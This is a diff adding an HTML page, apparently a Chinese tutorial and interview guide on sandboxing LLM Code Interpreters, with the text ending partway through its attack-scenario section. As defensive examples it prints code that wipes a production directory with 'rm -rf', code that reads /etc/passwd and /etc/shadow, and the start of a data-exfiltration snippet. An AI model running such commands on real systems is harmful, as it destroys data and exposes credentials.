@@ -1,0 +1,1180 @@
+<!DOCTYPE html>
+<html lang="zh-CN" data-theme="dark">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Code Interpreter 安全设计全解析</title>
+<style>
+/* ===== THEME VARIABLES ===== */
+:root[data-theme="dark"] {
+  --bg: #0f172a; --bg-card: #1e293b; --bg-code: #0d1117; --bg-sidebar: #111827;
+  --text: #e2e8f0; --text-muted: #94a3b8; --text-heading: #f8fafc;
+  --border: #334155; --hover: #2d3a4f; --nav-bg: rgba(15,23,42,0.95);
+  --accent: #38bdf8; --accent2: #818cf8; --accent3: #34d399; --accent4: #fb923c; --accent5: #f472b6;
+  --hero-grad: linear-gradient(135deg,#0f172a 0%,#1e1b4b 50%,#0f172a 100%);
+  --sidebar-active: rgba(56,189,248,0.15); --tag-bg: rgba(56,189,248,0.1); --tag-border: rgba(56,189,248,0.25);
+  --code-key: #ff7b72; --code-fn: #d2a8ff; --code-str: #a5d6ff; --code-cm: #8b949e; --code-num: #79c0ff;
+  --danger-bg: rgba(239,68,68,0.1); --danger-border: rgba(239,68,68,0.4);
+  --safe-bg: rgba(52,211,153,0.1); --safe-border: rgba(52,211,153,0.4);
+}
+:root[data-theme="light"] {
+  --bg: #f8fafc; --bg-card: #ffffff; --bg-code: #f1f5f9; --bg-sidebar: #f1f5f9;
+  --text: #1e293b; --text-muted: #64748b; --text-heading: #0f172a;
+  --border: #e2e8f0; --hover: #f1f5f9; --nav-bg: rgba(248,250,252,0.97);
+  --accent: #0284c7; --accent2: #6d28d9; --accent3: #059669; --accent4: #ea580c; --accent5: #db2777;
+  --hero-grad: linear-gradient(135deg,#f0f9ff 0%,#e0e7ff 50%,#f0f9ff 100%);
+  --sidebar-active: rgba(2,132,199,0.1); --tag-bg: rgba(2,132,199,0.08); --tag-border: rgba(2,132,199,0.2);
+  --code-key: #b91c1c; --code-fn: #6d28d9; --code-str: #047857; --code-cm: #6b7280; --code-num: #0369a1;
+  --danger-bg: rgba(239,68,68,0.08); --danger-border: rgba(239,68,68,0.3);
+  --safe-bg: rgba(52,211,153,0.08); --safe-border: rgba(52,211,153,0.3);
+}
+:root[data-theme="auto"] {
+  --bg: #fafafa; --bg-card: #ffffff; --bg-code: #f4f4f5; --bg-sidebar: #f4f4f5;
+  --text: #18181b; --text-muted: #71717a; --text-heading: #09090b;
+  --border: #e4e4e7; --hover: #f4f4f5; --nav-bg: rgba(250,250,250,0.97);
+  --accent: #3b82f6; --accent2: #8b5cf6; --accent3: #10b981; --accent4: #f59e0b; --accent5: #ec4899;
+  --hero-grad: linear-gradient(135deg,#eff6ff 0%,#f5f3ff 50%,#eff6ff 100%);
+  --sidebar-active: rgba(59,130,246,0.1); --tag-bg: rgba(59,130,246,0.08); --tag-border: rgba(59,130,246,0.2);
+  --code-key: #dc2626; --code-fn: #7c3aed; --code-str: #065f46; --code-cm: #6b7280; --code-num: #1d4ed8;
+  --danger-bg: rgba(239,68,68,0.07); --danger-border: rgba(239,68,68,0.25);
+  --safe-bg: rgba(52,211,153,0.07); --safe-border: rgba(52,211,153,0.25);
+}
+
+* { margin:0; padding:0; box-sizing:border-box; }
+body { font-family:-apple-system,BlinkMacSystemFont,'Segoe UI','PingFang SC','Microsoft YaHei',sans-serif; background:var(--bg); color:var(--text); line-height:1.7; scroll-behavior:smooth; transition:background .3s,color .3s; }
+a { color:var(--accent); text-decoration:none; }
+a:hover { opacity:.8; }
+code { font-family:'Fira Code','JetBrains Mono','Consolas',monospace; font-size:.85em; background:var(--bg-code); padding:1px 6px; border-radius:4px; border:1px solid var(--border); }
+
+/* ===== HERO ===== */
+.hero { text-align:center; padding:52px 20px 36px; background:var(--hero-grad); border-bottom:1px solid var(--border); }
+.hero h1 { font-size:2.4em; background:linear-gradient(135deg,var(--accent),var(--accent2),var(--accent5)); -webkit-background-clip:text; -webkit-text-fill-color:transparent; margin-bottom:10px; font-weight:800; }
+.hero p { color:var(--text-muted); font-size:1.02em; max-width:700px; margin:0 auto 18px; }
+.hero-badges { display:flex; gap:10px; justify-content:center; flex-wrap:wrap; margin-bottom:18px; }
+.badge { padding:4px 14px; border-radius:20px; font-size:.82em; border:1px solid var(--border); color:var(--text-muted); background:var(--bg-card); }
+.theme-btns { display:flex; gap:6px; justify-content:center; }
+.theme-btn { padding:6px 16px; border-radius:20px; border:1px solid var(--border); background:var(--bg-card); color:var(--text-muted); font-size:.82em; cursor:pointer; transition:all .2s; }
+.theme-btn.active, .theme-btn:hover { background:var(--accent); color:#fff; border-color:var(--accent); }
+
+/* ===== TOP NAV ===== */
+.topnav-wrapper { position:sticky; top:0; z-index:200; background:var(--nav-bg); backdrop-filter:blur(12px); border-bottom:1px solid var(--border); padding:8px 12px; }
+.topnav-inner { max-width:1400px; margin:0 auto; display:flex; flex-wrap:wrap; gap:5px; align-items:center; }
+.topnav-label { font-size:.78em; color:var(--text-muted); font-weight:600; margin-right:4px; white-space:nowrap; }
+.nav-btn { padding:4px 12px; border-radius:8px; border:1px solid var(--border); background:var(--bg-card); color:var(--text-muted); font-size:.79em; cursor:pointer; white-space:nowrap; transition:all .2s; }
+.nav-btn:hover, .nav-btn.active { background:var(--accent); color:#fff; border-color:var(--accent); }
+
+/* ===== LAYOUT ===== */
+.layout { display:flex; max-width:1400px; margin:0 auto; }
+
+/* ===== LEFT SIDEBAR ===== */
+.sidebar { width:230px; flex-shrink:0; position:sticky; top:54px; height:calc(100vh - 54px); overflow-y:auto; border-right:1px solid var(--border); background:var(--bg-sidebar); padding:16px 0; scrollbar-width:thin; scrollbar-color:var(--border) transparent; }
+.sidebar::-webkit-scrollbar { width:4px; }
+.sidebar::-webkit-scrollbar-thumb { background:var(--border); border-radius:4px; }
+.sidebar-title { font-size:.72em; font-weight:700; color:var(--text-muted); padding:0 16px 8px; text-transform:uppercase; letter-spacing:.06em; }
+.sidebar-item { display:block; padding:7px 16px; font-size:.83em; color:var(--text-muted); border-left:2px solid transparent; transition:all .18s; cursor:pointer; }
+.sidebar-item:hover { background:var(--hover); color:var(--text); }
+.sidebar-item.active { color:var(--accent); background:var(--sidebar-active); border-left-color:var(--accent); font-weight:600; }
+.sidebar-sub { padding-left:28px; font-size:.78em; }
+
+/* ===== MAIN ===== */
+.main { flex:1; min-width:0; padding:0 0 60px; }
+.section { padding:36px 32px; border-bottom:1px solid var(--border); }
+.section:last-child { border-bottom:none; }
+.section[id] { scroll-margin-top:100px; }
+
+/* ===== SEC HEADER ===== */
+.sec-header { display:flex; align-items:flex-start; gap:14px; margin-bottom:18px; }
+.ch-num { width:44px; height:44px; border-radius:12px; display:flex; align-items:center; justify-content:center; font-size:1.1em; font-weight:700; flex-shrink:0; }
+.sec-titles { flex:1; }
+.sec-titles h2 { font-size:1.4em; color:var(--text-heading); }
+.sec-titles .sub { font-size:.82em; color:var(--text-muted); margin-top:4px; }
+.sec-desc { color:var(--text-muted); font-size:.93em; margin-bottom:18px; line-height:1.7; }
+
+/* ===== KP GRID ===== */
+.kp-grid { display:grid; grid-template-columns:repeat(auto-fill,minmax(280px,1fr)); gap:14px; margin-bottom:18px; }
+.kp-card { background:var(--bg-card); border:1px solid var(--border); border-radius:12px; padding:18px; transition:border-color .2s,box-shadow .2s; }
+.kp-card:hover { border-color:var(--accent); box-shadow:0 4px 16px rgba(0,0,0,.1); }
+.kp-card h4 { font-size:.95em; margin-bottom:8px; color:var(--accent); }
+.kp-card p { font-size:.86em; color:var(--text-muted); line-height:1.7; }
+.kp-card ul { font-size:.85em; color:var(--text-muted); margin-left:14px; line-height:1.85; }
+.kp-card .danger { color:#f87171; }
+.kp-card .safe { color:#34d399; }
+
+/* ===== CODE BLOCK ===== */
+.code-block { background:var(--bg-code); border:1px solid var(--border); border-radius:10px; overflow:hidden; margin:12px 0; }
+.code-header { padding:8px 16px; background:var(--bg-card); border-bottom:1px solid var(--border); display:flex; justify-content:space-between; align-items:center; font-size:.78em; color:var(--text-muted); }
+.code-lang { background:var(--accent); color:#fff; padding:2px 8px; border-radius:4px; font-size:.85em; font-weight:600; }
+.code-danger { background:#ef4444; color:#fff; padding:2px 8px; border-radius:4px; font-size:.85em; font-weight:600; }
+.code-block pre { padding:16px; overflow-x:auto; font-family:'Fira Code','JetBrains Mono',monospace; font-size:.84em; line-height:1.75; }
+.kw { color:var(--code-key); font-weight:600; }
+.fn { color:var(--code-fn); }
+.str { color:var(--code-str); }
+.cm { color:var(--code-cm); font-style:italic; }
+.num { color:var(--code-num); }
+.danger-line { background:rgba(239,68,68,.15); display:block; margin:0 -16px; padding:0 16px; }
+
+/* ===== FLOW ===== */
+.flow-wrap { background:var(--bg-card); border:1px solid var(--border); border-radius:14px; padding:22px; margin:14px 0; }
+.flow-title { font-weight:700; color:var(--accent); margin-bottom:16px; font-size:.95em; }
+.flow-row { display:flex; align-items:center; justify-content:center; flex-wrap:wrap; gap:8px; }
+.flow-box { padding:10px 18px; border-radius:8px; font-size:.85em; font-weight:600; text-align:center; border:1px solid; white-space:nowrap; }
+.flow-arrow { color:var(--text-muted); font-size:1.1em; }
+
+/* ===== STEP FLOW ===== */
+.step-list { display:flex; flex-direction:column; gap:0; }
+.step-item { display:flex; gap:16px; align-items:stretch; }
+.step-left { display:flex; flex-direction:column; align-items:center; width:44px; flex-shrink:0; }
+.step-dot { width:36px; height:36px; border-radius:50%; display:flex; align-items:center; justify-content:center; font-weight:700; font-size:.9em; flex-shrink:0; border:2px solid; }
+.step-line { width:2px; flex:1; min-height:20px; margin:4px 0; }
+.step-body { flex:1; padding-bottom:24px; }
+.step-title { font-weight:700; font-size:.98em; color:var(--text-heading); margin-bottom:6px; }
+.step-desc { font-size:.87em; color:var(--text-muted); line-height:1.7; }
+.step-security { display:inline-flex; align-items:center; gap:5px; padding:2px 10px; border-radius:10px; font-size:.75em; font-weight:700; background:rgba(251,146,60,.15); color:#fb923c; border:1px solid rgba(251,146,60,.3); margin-bottom:6px; }
+
+/* ===== COMPARISON TABLE ===== */
+.table-wrap { overflow-x:auto; margin:12px 0; }
+table { width:100%; border-collapse:collapse; font-size:.88em; }
+th { background:var(--bg-card); color:var(--text-heading); font-weight:700; padding:11px 14px; border:1px solid var(--border); text-align:left; }
+td { padding:10px 14px; border:1px solid var(--border); color:var(--text-muted); vertical-align:top; }
+tr:hover td { background:var(--hover); }
+.highlight-col { background:rgba(52,211,153,.08) !important; }
+.highlight-col td, th.highlight-col { color:var(--accent3) !important; }
+.best { background:rgba(52,211,153,.08); border-left:3px solid var(--accent3) !important; }
+
+/* ===== WHITELIST/BLACKLIST ===== */
+.list-grid { display:grid; grid-template-columns:1fr 1fr; gap:16px; margin:14px 0; }
+.list-card { border-radius:12px; padding:18px; border:1px solid; }
+.list-card.safe-card { background:var(--safe-bg); border-color:var(--safe-border); }
+.list-card.danger-card { background:var(--danger-bg); border-color:var(--danger-border); }
+.list-card h4 { font-size:.95em; font-weight:700; margin-bottom:12px; display:flex; align-items:center; gap:8px; }
+.list-card.safe-card h4 { color:#34d399; }
+.list-card.danger-card h4 { color:#f87171; }
+.list-item { display:flex; align-items:flex-start; gap:8px; padding:6px 0; border-bottom:1px solid rgba(255,255,255,.05); font-size:.85em; }
+.list-item:last-child { border-bottom:none; }
+.list-item-name { font-family:'Fira Code',monospace; font-weight:600; flex-shrink:0; min-width:120px; }
+.list-card.safe-card .list-item-name { color:#34d399; }
+.list-card.danger-card .list-item-name { color:#f87171; }
+.list-item-desc { color:var(--text-muted); }
+
+/* ===== TIP BOXES ===== */
+.tip { padding:14px 18px; border-radius:10px; margin:12px 0; border:1px solid; font-size:.88em; line-height:1.7; }
+.tip-info { background:var(--sidebar-active); border-color:var(--accent); }
+.tip-warn { background:rgba(251,146,60,.08); border-color:var(--accent4); color:var(--text-muted); }
+.tip-danger { background:var(--danger-bg); border-color:var(--danger-border); color:var(--text-muted); }
+.tip-success { background:var(--safe-bg); border-color:var(--safe-border); color:var(--text-muted); }
+
+/* ===== ACCORDION ===== */
+.accordion { border:1px solid var(--border); border-radius:10px; margin-bottom:10px; overflow:hidden; }
+.acc-header { padding:13px 18px; cursor:pointer; display:flex; justify-content:space-between; align-items:center; background:var(--bg-card); font-size:.92em; font-weight:600; color:var(--text-heading); transition:background .2s; user-select:none; }
+.acc-header:hover { background:var(--hover); }
+.acc-arrow { font-size:.7em; transition:transform .25s; color:var(--text-muted); }
+.acc-body { display:none; padding:16px 18px; background:var(--bg); border-top:1px solid var(--border); font-size:.88em; color:var(--text-muted); line-height:1.75; }
+.acc-body.open { display:block; }
+.acc-arrow.open { transform:rotate(90deg); }
+
+/* ===== TAGS ===== */
+.tags { display:flex; gap:6px; flex-wrap:wrap; margin-top:12px; }
+.tag { padding:3px 10px; border-radius:20px; font-size:.77em; background:var(--tag-bg); border:1px solid var(--tag-border); color:var(--accent); }
+
+/* ===== INTERVIEW BOX ===== */
+.interview-box { background:var(--bg-card); border:2px solid var(--accent2); border-radius:14px; padding:22px; margin:16px 0; }
+.interview-q { color:var(--accent4); font-weight:700; font-size:.9em; margin-bottom:6px; display:flex; gap:8px; align-items:flex-start; }
+.interview-a { color:var(--text-muted); font-size:.88em; line-height:1.75; padding-left:24px; }
+
+/* ===== MEDIA ===== */
+@media(max-width:900px) { .sidebar{display:none;} .section{padding:28px 18px;} .hero h1{font-size:1.85em;} .list-grid{grid-template-columns:1fr;} }
+</style>
+</head>
+<body>
+
+<!-- ===== HERO ===== -->
+<div class="hero">
+  <h1>Code Interpreter 安全设计全解析</h1>
+  <p>从 exec() 的危险到沙箱设计，从白名单机制到 8 步执行流程，面试官真正想考的系统设计能力全在这里</p>
+  <div class="hero-badges">
+    <span class="badge">🛡️ 沙箱安全</span>
+    <span class="badge">🐍 Python 受限执行</span>
+    <span class="badge">🐳 Docker 隔离</span>
+    <span class="badge">☁️ E2B 云沙箱</span>
+    <span class="badge">📋 白名单/黑名单</span>
+    <span class="badge">🎯 面试必备</span>
+    <span class="badge"><a href="https://mp.weixin.qq.com/s/sHuP5B6bfxpE9p7LOWDcWA" target="_blank" style="color:inherit">📖 原文链接</a></span>
+  </div>
+  <div class="theme-btns">
+    <button class="theme-btn active" onclick="setTheme('dark')">🌙 深色</button>
+    <button class="theme-btn" onclick="setTheme('light')">☀️ 浅色</button>
+    <button class="theme-btn" onclick="setTheme('auto')">🎨 混搭</button>
+  </div>
+</div>
+
+<!-- ===== TOP NAV ===== -->
+<div class="topnav-wrapper">
+  <div class="topnav-inner">
+    <span class="topnav-label">章节：</span>
+    <button class="nav-btn" onclick="goto('overview')">🗺️ 全览</button>
+    <button class="nav-btn" onclick="goto('background')">🎯 背景</button>
+    <button class="nav-btn" onclick="goto('danger')">⚠️ exec 的危险</button>
+    <button class="nav-btn" onclick="goto('sandbox')">🏖️ 三种沙箱方案</button>
+    <button class="nav-btn" onclick="goto('whitelist')">📋 白名单/黑名单</button>
+    <button class="nav-btn" onclick="goto('flow')">🔄 8步执行流程</button>
+    <button class="nav-btn" onclick="goto('pitfalls')">🔧 踩坑记录</button>
+    <button class="nav-btn" onclick="goto('interview')">🎤 面试答题框架</button>
+    <button class="nav-btn" onclick="goto('summary')">📌 核心结论</button>
+  </div>
+</div>
+
+<!-- ===== LAYOUT ===== -->
+<div class="layout">
+
+<!-- ===== SIDEBAR ===== -->
+<nav class="sidebar" id="sidebar">
+  <div class="sidebar-title">目录导航</div>
+  <a class="sidebar-item" onclick="goto('overview')">🗺️ 思维导图全览</a>
+  <a class="sidebar-item" onclick="goto('background')">🎯 为什么需要 Code Interpreter</a>
+  <a class="sidebar-item sidebar-sub" onclick="goto('background')">RAG 的能力边界</a>
+  <a class="sidebar-item sidebar-sub" onclick="goto('background')">项目实战：拓业智询</a>
+  <a class="sidebar-item" onclick="goto('danger')">⚠️ exec() 有多危险</a>
+  <a class="sidebar-item sidebar-sub" onclick="goto('danger')">攻击场景 1：删文件</a>
+  <a class="sidebar-item sidebar-sub" onclick="goto('danger')">攻击场景 2：读敏感文件</a>
+  <a class="sidebar-item sidebar-sub" onclick="goto('danger')">攻击场景 3：外传数据</a>
+  <a class="sidebar-item" onclick="goto('sandbox')">🏖️ 三种沙箱方案</a>
+  <a class="sidebar-item sidebar-sub" onclick="goto('sandbox')">方案一：受限 exec</a>
+  <a class="sidebar-item sidebar-sub" onclick="goto('sandbox')">方案二：Docker 隔离</a>
+  <a class="sidebar-item sidebar-sub" onclick="goto('sandbox')">方案三：E2B 云沙箱</a>
+  <a class="sidebar-item" onclick="goto('whitelist')">📋 白名单/黑名单设计</a>
+  <a class="sidebar-item sidebar-sub" onclick="goto('whitelist')">允许模块白名单</a>
+  <a class="sidebar-item sidebar-sub" onclick="goto('whitelist')">禁止模块黑名单</a>
+  <a class="sidebar-item sidebar-sub" onclick="goto('whitelist')">AST 静态扫描</a>
+  <a class="sidebar-item" onclick="goto('flow')">🔄 8步完整执行流程</a>
+  <a class="sidebar-item" onclick="goto('pitfalls')">🔧 实战踩坑记录</a>
+  <a class="sidebar-item" onclick="goto('interview')">🎤 面试答题框架</a>
+  <a class="sidebar-item" onclick="goto('summary')">📌 核心结论</a>
+</nav>
+
+<!-- ===== MAIN ===== -->
+<main class="main">
+
+<!-- ========== OVERVIEW ========== -->
+<div class="section" id="overview">
+  <h2 style="color:var(--accent);margin-bottom:18px;font-size:1.3em;">🗺️ 知识全览思维导图</h2>
+
+  <div class="flow-wrap">
+    <div class="flow-title">Code Interpreter 安全体系架构</div>
+    <svg viewBox="0 0 760 360" width="100%" xmlns="http://www.w3.org/2000/svg" font-family="-apple-system,sans-serif" style="display:block;max-width:760px;margin:0 auto;">
+      <!-- center -->
+      <ellipse cx="380" cy="180" rx="90" ry="42" fill="none" stroke="#38bdf8" stroke-width="2"/>
+      <text x="380" y="175" text-anchor="middle" fill="#7dd3fc" font-size="13" font-weight="700">Code Interpreter</text>
+      <text x="380" y="193" text-anchor="middle" fill="#7dd3fc" font-size="10">安全执行体系</text>
+      <!-- lines -->
+      <line x1="292" y1="165" x2="168" y2="90" stroke="#f87171" stroke-width="1.5" stroke-dasharray="4,3" opacity=".8"/>
+      <line x1="295" y1="180" x2="120" y2="180" stroke="#818cf8" stroke-width="1.5" stroke-dasharray="4,3" opacity=".8"/>
+      <line x1="292" y1="196" x2="168" y2="270" stroke="#fb923c" stroke-width="1.5" stroke-dasharray="4,3" opacity=".8"/>
+      <line x1="468" y1="165" x2="592" y2="90" stroke="#34d399" stroke-width="1.5" stroke-dasharray="4,3" opacity=".8"/>
+      <line x1="470" y1="180" x2="640" y2="180" stroke="#f472b6" stroke-width="1.5" stroke-dasharray="4,3" opacity=".8"/>
+      <line x1="468" y1="196" x2="592" y2="270" stroke="#38bdf8" stroke-width="1.5" stroke-dasharray="4,3" opacity=".8"/>
+      <line x1="380" y1="138" x2="380" y2="36" stroke="#818cf8" stroke-width="1.5" stroke-dasharray="4,3" opacity=".8"/>
+      <!-- nodes -->
+      <rect x="66" y="64" rx="8" ry="8" width="104" height="52" fill="none" stroke="#f87171" stroke-width="1.5"/>
+      <text x="118" y="84" text-anchor="middle" fill="#f87171" font-size="11" font-weight="600">⚠️ 威胁模型</text>
+      <text x="118" y="100" text-anchor="middle" fill="#f87171" font-size="9.5">系统命令/文件IO</text>
+      <text x="118" y="112" text-anchor="middle" fill="#f87171" font-size="9.5">网络外传数据</text>
+      <rect x="20" y="156" rx="8" ry="8" width="104" height="52" fill="none" stroke="#818cf8" stroke-width="1.5"/>
+      <text x="72" y="176" text-anchor="middle" fill="#a5b4fc" font-size="11" font-weight="600">🏖️ 沙箱方案</text>
+      <text x="72" y="192" text-anchor="middle" fill="#a5b4fc" font-size="9.5">exec/Docker/E2B</text>
+      <text x="72" y="204" text-anchor="middle" fill="#a5b4fc" font-size="9.5">三档安全级别</text>
+      <rect x="66" y="246" rx="8" ry="8" width="104" height="52" fill="none" stroke="#fb923c" stroke-width="1.5"/>
+      <text x="118" y="266" text-anchor="middle" fill="#fdba74" font-size="11" font-weight="600">📋 白/黑名单</text>
+      <text x="118" y="282" text-anchor="middle" fill="#fdba74" font-size="9.5">模块/函数/模式</text>
+      <text x="118" y="294" text-anchor="middle" fill="#fdba74" font-size="9.5">AST 静态分析</text>
+      <rect x="590" y="64" rx="8" ry="8" width="104" height="52" fill="none" stroke="#34d399" stroke-width="1.5"/>
+      <text x="642" y="84" text-anchor="middle" fill="#6ee7b7" font-size="11" font-weight="600">🔄 8步流程</text>
+      <text x="642" y="100" text-anchor="middle" fill="#6ee7b7" font-size="9.5">接收→生成→扫描</text>
+      <text x="642" y="112" text-anchor="middle" fill="#6ee7b7" font-size="9.5">沙箱→超时→输出</text>
+      <rect x="636" y="156" rx="8" ry="8" width="104" height="52" fill="none" stroke="#f472b6" stroke-width="1.5"/>
+      <text x="688" y="176" text-anchor="middle" fill="#f9a8d4" font-size="11" font-weight="600">🔧 工程实战</text>
+      <text x="688" y="192" text-anchor="middle" fill="#f9a8d4" font-size="9.5">无头渲染/超时</text>
+      <text x="688" y="204" text-anchor="middle" fill="#f9a8d4" font-size="9.5">中文字体/语法检查</text>
+      <rect x="590" y="246" rx="8" ry="8" width="104" height="52" fill="none" stroke="#38bdf8" stroke-width="1.5"/>
+      <text x="642" y="266" text-anchor="middle" fill="#7dd3fc" font-size="11" font-weight="600">🎤 面试答法</text>
+      <text x="642" y="282" text-anchor="middle" fill="#7dd3fc" font-size="9.5">威胁模型→方案</text>
+      <text x="642" y="294" text-anchor="middle" fill="#7dd3fc" font-size="9.5">→白名单→边界</text>
+      <rect x="310" y="8" rx="8" ry="8" width="140" height="44" fill="none" stroke="#818cf8" stroke-width="1.5"/>
+      <text x="380" y="26" text-anchor="middle" fill="#a5b4fc" font-size="11" font-weight="600">🎯 为什么需要</text>
+      <text x="380" y="42" text-anchor="middle" fill="#a5b4fc" font-size="9.5">RAG 能力升级：查询→计算</text>
+    </svg>
+  </div>
+
+  <div class="flow-wrap" style="margin-top:16px;">
+    <div class="flow-title">🛡️ 四层纵深安全防御体系</div>
+    <div class="flow-row">
+      <div class="flow-box" style="background:rgba(129,140,248,.12);border-color:#818cf8;color:#818cf8;">Prompt 层<br><span style="font-size:.8em;font-weight:400;">引导 LLM 生成安全代码</span></div>
+      <span class="flow-arrow">→</span>
+      <div class="flow-box" style="background:rgba(251,146,60,.12);border-color:#fb923c;color:#fb923c;">静态扫描层<br><span style="font-size:.8em;font-weight:400;">正则 + AST 分析</span></div>
+      <span class="flow-arrow">→</span>
+      <div class="flow-box" style="background:rgba(244,114,182,.12);border-color:#f472b6;color:#f472b6;">沙箱执行层<br><span style="font-size:.8em;font-weight:400;">受限环境/容器隔离</span></div>
+      <span class="flow-arrow">→</span>
+      <div class="flow-box" style="background:rgba(52,211,153,.12);border-color:#34d399;color:#34d399;">超时监控层<br><span style="font-size:.8em;font-weight:400;">10 秒硬性限制</span></div>
+    </div>
+    <div class="tip tip-info" style="margin-top:14px;margin-bottom:0;">💡 核心原则：<strong>单层防御必然被绕过，四层叠加才是完整方案。</strong>每层独立失效，其他层仍然生效。</div>
+  </div>
+  <div class="tags"><span class="tag">Code Interpreter</span><span class="tag">沙箱安全</span><span class="tag">纵深防御</span><span class="tag">RAG 系统</span><span class="tag">Agent</span></div>
+</div>
+
+<!-- ========== BACKGROUND ========== -->
+<div class="section" id="background">
+  <div class="sec-header">
+    <div class="ch-num" style="background:rgba(129,140,248,.15);color:#818cf8;">🎯</div>
+    <div class="sec-titles">
+      <h2>为什么 RAG 系统需要 Code Interpreter</h2>
+      <div class="sub">从"查询知识"到"执行计算"的能力升级</div>
+    </div>
+  </div>
+  <p class="sec-desc">纯 RAG 架构的本质是"检索+生成文本"，它不会执行计算，不会处理结构化数据，不会生成图表。Code Interpreter 让 Agent 突破这一能力边界。</p>
+
+  <div class="kp-grid">
+    <div class="kp-card">
+      <h4>📚 RAG 擅长的场景</h4>
+      <ul>
+        <li>查询知识库文档：「这款理财产品锁定期多久？」</li>
+        <li>文档摘要和问答</li>
+        <li>基于文本的语义检索</li>
+        <li>知识库内容的对话理解</li>
+      </ul>
+    </div>
+    <div class="kp-card">
+      <h4>🚫 RAG 无法完成的场景</h4>
+      <ul class="danger">
+        <li>处理用户上传的 Excel 数据文件</li>
+        <li>执行数学计算和统计分析</li>
+        <li>生成图表（饼图、折线图、雷达图）</li>
+        <li>对结构化数据做聚类、排序、筛选</li>
+      </ul>
+    </div>
+    <div class="kp-card">
+      <h4>✅ Code Interpreter 补全的能力</h4>
+      <ul class="safe">
+        <li>读取 Excel 文件，解析结构化数据</li>
+        <li>LLM 按需求生成 Python 分析代码</li>
+        <li>在沙箱里安全执行代码</li>
+        <li>返回图表和分析结论给用户</li>
+      </ul>
+    </div>
+    <div class="kp-card">
+      <h4>🏦 实战案例：拓业智询</h4>
+      <p>某银行对公客户经理智能助手。客户经理上传企业财务数据（Excel），AI 自动分析财务健康度，生成偿债能力、盈利能力、运营效率三维雷达图。上线后工作效率显著提升。</p>
+    </div>
+  </div>
+
+  <div class="flow-wrap">
+    <div class="flow-title">RAG → RAG + Code Interpreter 能力对比</div>
+    <div style="display:grid;grid-template-columns:1fr 1fr;gap:16px;">
+      <div style="background:var(--danger-bg);border:1px solid var(--danger-border);border-radius:10px;padding:16px;">
+        <div style="color:#f87171;font-weight:700;margin-bottom:10px;font-size:.92em;">❌ 纯 RAG 架构</div>
+        <div class="flow-row" style="flex-direction:column;gap:6px;padding:0;">
+          <div class="flow-box" style="width:100%;background:rgba(239,68,68,.1);border-color:#f87171;color:#f87171;">用户提问（文本）</div>
+          <div style="color:var(--text-muted);font-size:1.2em;">↓</div>
+          <div class="flow-box" style="width:100%;background:rgba(239,68,68,.1);border-color:#f87171;color:#f87171;">向量检索相关文档</div>
+          <div style="color:var(--text-muted);font-size:1.2em;">↓</div>
+          <div class="flow-box" style="width:100%;background:rgba(239,68,68,.1);border-color:#f87171;color:#f87171;">LLM 生成文字答案</div>
+        </div>
+        <div style="color:#f87171;font-size:.82em;margin-top:10px;">⚠️ 无法处理数据文件，无法执行计算</div>
+      </div>
+      <div style="background:var(--safe-bg);border:1px solid var(--safe-border);border-radius:10px;padding:16px;">
+        <div style="color:#34d399;font-weight:700;margin-bottom:10px;font-size:.92em;">✅ RAG + Code Interpreter</div>
+        <div class="flow-row" style="flex-direction:column;gap:6px;padding:0;">
+          <div class="flow-box" style="width:100%;background:rgba(52,211,153,.1);border-color:#34d399;color:#34d399;">用户提问 + 上传数据文件</div>
+          <div style="color:var(--text-muted);font-size:1.2em;">↓</div>
+          <div class="flow-box" style="width:100%;background:rgba(52,211,153,.1);border-color:#34d399;color:#34d399;">LLM 生成分析代码</div>
+          <div style="color:var(--text-muted);font-size:1.2em;">↓</div>
+          <div class="flow-box" style="width:100%;background:rgba(52,211,153,.1);border-color:#34d399;color:#34d399;">沙箱执行 → 返回图表</div>
+        </div>
+        <div style="color:#34d399;font-size:.82em;margin-top:10px;">✅ 数据分析、图表生成、统计计算全支持</div>
+      </div>
+    </div>
+  </div>
+  <div class="tags"><span class="tag">RAG</span><span class="tag">Code Interpreter</span><span class="tag">Agent 能力扩展</span><span class="tag">数据分析</span><span class="tag">图表生成</span></div>
+</div>
+
+<!-- ========== DANGER ========== -->
+<div class="section" id="danger">
+  <div class="sec-header">
+    <div class="ch-num" style="background:rgba(239,68,68,.15);color:#f87171;">⚠️</div>
+    <div class="sec-titles">
+      <h2>exec() 直接用，有多危险</h2>
+      <div class="sub">三个真实攻击场景，每一个都是生产事故</div>
+    </div>
+  </div>
+  <p class="sec-desc">最直接的代码执行方式是 <code>exec(code)</code>，但在生产环境中这等同于把服务器钥匙交给了用户。LLM 可能被注入恶意指令，用户也可能直接在请求里嵌入攻击逻辑。</p>
+
+  <div class="code-block">
+    <div class="code-header"><span class="code-danger">危险代码</span><span>exec() 直接执行 —— 完全无防护</span></div>
+<pre>code = llm.<span class="fn">generate</span>(user_request)
+<span class="danger-line">exec(code)  <span class="cm"># ❌ 生产环境绝对不能这样用！</span></span></pre>
+  </div>
+
+  <div class="kp-grid">
+    <div class="kp-card" style="border-color:rgba(239,68,68,.4);background:var(--danger-bg);">
+      <h4 style="color:#f87171;">🔥 攻击场景 1：删除服务器文件</h4>
+      <div class="code-block" style="margin-top:8px;">
+        <div class="code-header"><span class="code-danger">恶意代码</span></div>
+<pre><span class="kw">import</span> os
+os.<span class="fn">system</span>(<span class="str">"rm -rf /data/production"</span>)</pre>
+      </div>
+      <p style="font-size:.83em;margin-top:8px;">生产数据库文件、模型权重、用户上传数据，一行命令全部清空。exec() 毫不犹豫地执行。</p>
+    </div>
+    <div class="kp-card" style="border-color:rgba(239,68,68,.4);background:var(--danger-bg);">
+      <h4 style="color:#f87171;">🔑 攻击场景 2：读取系统敏感文件</h4>
+      <div class="code-block" style="margin-top:8px;">
+        <div class="code-header"><span class="code-danger">恶意代码</span></div>
+<pre>passwd = <span class="fn">open</span>(<span class="str">'/etc/passwd'</span>).<span class="fn">read</span>()
+shadow = <span class="fn">open</span>(<span class="str">'/etc/shadow'</span>).<span class="fn">read</span>()
+<span class="fn">print</span>(shadow)  <span class="cm"># 密码哈希暴露在日志里</span></pre>
+      </div>
+      <p style="font-size:.83em;margin-top:8px;">服务器用户账户信息、加密后的密码哈希，就此泄露。</p>
+    </div>
+    <div class="kp-card" style="border-color:rgba(239,68,68,.4);background:var(--danger-bg);">
+      <h4 style="color:#f87171;">📡 攻击场景 3：网络外传敏感数据</h4>
+      <div class="code-block" style="margin-top:8px;">
+        <div class="code-header"><span class="code-danger">恶意代码</span></div>
+<pre><span class="kw">import</span> requests
+data = df.<span class="fn">to_json</span>()  <span class="cm"># 用户的财务数据</span>
